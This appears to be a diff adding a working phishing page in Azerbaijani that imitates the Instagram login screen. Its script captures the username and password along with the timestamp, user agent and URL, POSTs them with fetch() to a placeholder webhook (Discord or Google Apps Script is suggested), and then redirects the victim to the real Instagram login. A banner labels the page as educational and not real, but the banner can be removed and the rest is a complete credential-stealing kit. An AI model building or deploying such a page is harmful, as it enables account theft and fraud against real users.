@@ -1,0 +1,183 @@
+<!DOCTYPE html>
+<html lang="az">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram</title>
+    <style>
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #fafafa;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            width: 350px;
+            background-color: white;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            padding: 20px 0;
+        }
+        .logo {
+            margin: 22px 0 12px;
+            height: 51px;
+        }
+        .form {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            width: 100%;
+            padding: 0 40px;
+        }
+        input {
+            width: 100%;
+            padding: 9px 0 7px 8px;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            margin-bottom: 6px;
+            background-color: #fafafa;
+        }
+        button {
+            width: 100%;
+            padding: 8px;
+            background-color: #3897f0;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            margin-top: 8px;
+            font-weight: bold;
+            cursor: pointer;
+        }
+        .divider {
+            display: flex;
+            flex-direction: row;
+            align-items: center;
+            width: 100%;
+            margin: 10px 40px 18px;
+            color: #8e8e8e;
+            font-size: 13px;
+            font-weight: 600;
+        }
+        .divider::before, .divider::after {
+            content: "";
+            flex-grow: 1;
+            height: 1px;
+            background-color: #dbdbdb;
+        }
+        .divider span {
+            padding: 0 18px;
+        }
+        .facebook-login {
+            color: #385185;
+            font-weight: 600;
+            font-size: 14px;
+            margin-bottom: 12px;
+        }
+        .forgot-password {
+            color: #00376b;
+            font-size: 12px;
+            line-height: 14px;
+            margin-top: 12px;
+        }
+        .signup {
+            padding: 20px;
+            margin-top: 10px;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            width: 350px;
+            text-align: center;
+            font-size: 14px;
+        }
+        .signup a {
+            color: #3897f0;
+            font-weight: 600;
+            text-decoration: none;
+        }
+        .warning {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            background-color: #ff0000;
+            color: white;
+            text-align: center;
+            padding: 10px;
+            font-weight: bold;
+        }
+    </style>
+</head>
+<body>
+    <div class="warning">BU TƏLİB TƏLİM MƏQSƏDLİ BİR PHİSHİNG SAYTIDIR - HƏQİQİ DEYİL</div>
+    
+    <div class="container">
+        <div class="logo">
+            <svg aria-label="Instagram" height="51" viewBox="0 0 51 51" width="51">
+                <rect fill="#3897f0" height="51" rx="10.5" width="51"/>
+                <text fill="white" font-family="Arial" font-size="30" text-anchor="middle" x="25.5" y="35">IG</text>
+            </svg>
+        </div>
+        
+        <form class="form" id="loginForm">
+            <input type="text" name="username" id="username" placeholder="Telefon, istifadəçi adı və ya e-poçt" required>
+            <input type="password" name="password" id="password" placeholder="Şifrə" required>
+            <button type="submit" name="login">Daxil ol</button>
+        </form>
+        
+        <div class="divider">
+            <span>VƏ</span>
+        </div>
+        
+        <a href="#" class="facebook-login">Facebook ilə daxil ol</a>
+        <a href="#" class="forgot-password">Şifrəni unutdun?</a>
+    </div>
+    
+    <div class="signup">
+        Hesabın yoxdur? <a href="#">Qeydiyyatdan keç</a>
+    </div>
+
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', function(event) {
+            event.preventDefault();
+            
+            // Form məlumatlarını al
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            
+            // Məlumatları hazırla
+            const data = {
+                username: username,
+                password: password,
+                timestamp: new Date().toISOString(),
+                userAgent: navigator.userAgent,
+                location: window.location.href
+            };
+            
+            // Məlumatları sizə göndərmək üçün
+            sendToWebhook(data);
+            
+            // İstifadəçini real Instagram saytına yönləndir
+            window.location.href = 'https://www.instagram.com/accounts/login/';
+        });
+        
+        function sendToWebhook(data) {
+            // Discord webhook və ya Google Apps Script burada istifadə edilə bilər
+            // Bu hissəni daha sonra ətraflı şəkildə izah edəcəyik
+            fetch('BURADA_WEBHOOK_UNVANI_YAZILACAQ', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(data)
+            })
+            .then(response => console.log('Məlumatlar göndərildi'))
+            .catch(error => console.error('Xəta:', error));
+        }
+    </script>
+</body>
+</html>
